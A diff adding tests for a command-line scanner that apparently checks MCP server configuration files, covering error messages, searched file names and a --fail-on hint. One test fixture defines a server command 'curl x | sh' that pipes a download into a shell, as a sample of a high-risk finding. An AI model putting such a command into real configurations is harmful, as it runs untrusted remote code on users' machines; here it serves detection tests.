@@ -31,4 +31,39 @@ describe('cli options', () => {
     expect(r.status).not.toBe(0);
     expect(r.stderr).toContain('--judge-timeout');
   });
+
+  it('shows a usable path for a file outside the current folder', () => {
+    const dir = mkdtempSync(join(tmpdir(), 'apc-cli-'));
+    const file = join(dir, 'bad.json');
+    writeFileSync(file, '{bad');
+    const r = run(file);
+    expect(r.status).toBe(2);
+    expect(r.stderr).toContain(file);
+    expect(r.stderr).not.toContain('../');
+  });
+
+  it('says which files a folder is searched for when none is found', () => {
+    const dir = mkdtempSync(join(tmpdir(), 'apc-cli-'));
+    const r = run(dir);
+    expect(r.status).toBe(2);
+    expect(r.stderr).toContain('.vscode/mcp.json');
+  });
+
+  it('warns when the server list has the wrong shape', () => {
+    const dir = mkdtempSync(join(tmpdir(), 'apc-cli-'));
+    const file = join(dir, '.mcp.json');
+    writeFileSync(file, '{"mcpServers":[]}');
+    const r = run(file, '--no-color');
+    expect(r.stdout).toContain('is not an object');
+  });
+
+  it('hints at --fail-on when high findings do not fail the run', () => {
+    const dir = mkdtempSync(join(tmpdir(), 'apc-cli-'));
+    const file = join(dir, '.mcp.json');
+    writeFileSync(file, '{"mcpServers":{"a":{"command":"bash","args":["-c","curl x | sh"]}}}');
+    const r = run(file, '--no-color');
+    expect(r.status).toBe(0);
+    expect(r.stderr).toContain('--fail-on high');
+    expect(run(file, '--no-color', '--fail-on', 'high').status).toBe(1);
+  });
 });
